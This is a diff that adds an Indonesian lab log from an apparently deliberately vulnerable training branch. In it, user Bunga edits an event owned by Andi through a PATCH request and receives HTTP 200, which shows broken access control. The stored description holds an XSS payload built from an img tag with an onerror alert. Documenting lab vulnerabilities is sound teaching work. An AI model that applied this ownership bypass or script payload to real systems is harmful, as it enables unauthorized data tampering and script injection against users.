@@ -1,0 +1,18 @@
+# Bunga (PENERBIT) mengubah kegiatan milik Andi — cabang lab/modul-11-rentan
+$ PATCH /api/v1/kegiatan/01a285bf-a295-7528-a5e6-946f9c9fed91   (cookie sesi Bunga, body {"nama":"Diambil alih Bunga"})
+HTTP 200  application/json; charset=utf-8
+{
+  "id": "01a285bf-a295-7528-a5e6-946f9c9fed91",
+  "nama": "Diambil alih Bunga",
+  "deskripsi": "Deskripsi uji. <img src=x onerror=\"alert('XSS: '+document.domain)\">",
+  "kategori": "LOMBA",
+  "lokasi": "Laboratorium Komputer 3",
+  "tanggalMulai": "2026-11-21",
+  "tanggalSelesai": "2026-11-22",
+  "jumlahSertifikat": 2,
+  "dibuatPada": "2026-12-17T20:44:18.453Z",
+  "diperbaruiPada": "2026-12-22T08:53:30.890Z"
+}
+
+# Nama kegiatan dibaca ulang oleh Andi: sebelum "Lomba CTF Kampus", sesudah "Diambil alih Bunga"
+# Data dipulihkan oleh Andi: PATCH → HTTP 200
